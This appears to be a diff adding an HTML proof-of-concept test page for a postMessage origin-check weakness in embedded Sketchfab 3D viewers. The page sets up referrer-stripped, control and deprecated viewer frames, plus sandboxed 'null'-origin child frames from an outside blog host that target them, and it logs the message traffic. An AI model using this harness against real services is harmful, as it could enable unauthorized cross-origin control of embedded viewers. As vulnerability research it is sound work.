@@ -1,0 +1,55 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>i5734 Sketchfab viewer postMessage origin test v3</title>
+<body>
+<h1>i5734 viewer postMessage origin test v3 (public model e3c3072cab4b4ef2ba8bc796f588d1ef)</h1>
+<p>frame0 = no-referrer versioned (api_id=vuln1); frame1 = default-referrer versioned (api_id=ctl1, control); frame2 = default-referrer deprecated (no api_version). child0/1/2 = sandboxed opaque-origin ("null") frames targeting frame0/1/2.</p>
+<iframe id="v-nr" referrerpolicy="no-referrer" width="320" height="200" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&api_id=vuln1&autostart=1"></iframe>
+<iframe id="v-ctl" width="320" height="200" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&api_id=ctl1&autostart=1"></iframe>
+<iframe id="d-ctl" width="320" height="200" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?autostart=1"></iframe>
+<iframe id="c0" sandbox="allow-scripts" src="https://tanknight.blog/poc/p/mrp3am4nyr/i5734-child-inline.html?t=0&mode=versioned&iid=vuln1&n=child-vnr"></iframe>
+<iframe id="c1" sandbox="allow-scripts" src="https://tanknight.blog/poc/p/mrp3am4nyr/i5734-child-inline.html?t=1&mode=versioned&iid=ctl1&n=child-vctl"></iframe>
+<iframe id="c2" sandbox="allow-scripts" src="https://tanknight.blog/poc/p/mrp3am4nyr/i5734-child-inline.html?t=2&mode=deprecated&n=child-dep"></iframe>
+<pre id="log"></pre>
+<script>
+var L = [];
+var pre = document.getElementById('log');
+function add(tag, o) { L.push(tag + ' ' + JSON.stringify(o)); pre.textContent = L.join('\n'); }
+function fidx(src) { for (var i = 0; i < window.frames.length; i++) { try { if (window.frames[i] === src) return i; } catch(e){} } return -1; }
+function brief(d) {
+  if (!d || typeof d !== 'object') return d;
+  var o = {};
+  ['type','instanceId','requestId','command','status','nonce','note','source','error','event','member'].forEach(function(k){ if (d[k] !== undefined) o[k] = d[k]; });
+  if (Array.isArray(d.results)) {
+    o.results = d.results.map(function(x){
+      if (Array.isArray(x)) return {arrayLen:x.length, sample:x.slice(0,10), json:(JSON.stringify(x)||'').slice(0,500)};
+      return x;
+    });
+  }
+  if (d.relay) return d;
+  return o;
+}
+add('top-start', {origin: location.origin, href: location.href, frames: window.frames.length});
+var topInitSent = false, topListSent = false;
+window.addEventListener('message', function(e){
+  var d = e.data;
+  if (d && d.relay === true) { add('relay', {origin:e.origin, fromFrame:fidx(e.source), msg:d}); return; }
+  add('msg', {origin:e.origin, fromFrame:fidx(e.source), data:brief(d)});
+  if (e.origin !== 'https://sketchfab.com' || !d) return;
+  if (d.type === 'api.ready') {
+    add('seen-ready', {instanceId:d.instanceId, error:d.error, fromFrame:fidx(e.source)});
+    if (d.instanceId === 'ctl1' && !topInitSent) {
+      topInitSent = true;
+      add('top-send', {toFrame:1, note:'positive control from legitimate parent origin tanknight.blog', msg:{type:'api.initialize', requestId:'top-init', name:'1.12.1', instanceId:'ctl1'}});
+      window.frames[1].postMessage({type:'api.initialize', requestId:'top-init', name:'1.12.1', instanceId:'ctl1'}, 'https://sketchfab.com');
+    }
+  }
+  if (d.type === 'api.initialize.result' && d.requestId === 'top-init' && !topListSent) {
+    topListSent = true;
+    add('top-send', {toFrame:1, note:'positive control getAnnotationList from tanknight.blog parent', msg:{type:'api.request', instanceId:'ctl1', requestId:'top-list', member:'getAnnotationList', arguments:[]}});
+    window.frames[1].postMessage({type:'api.request', instanceId:'ctl1', requestId:'top-list', member:'getAnnotationList', arguments:[]}, 'https://sketchfab.com');
+  }
+});
+</script>
+</body>
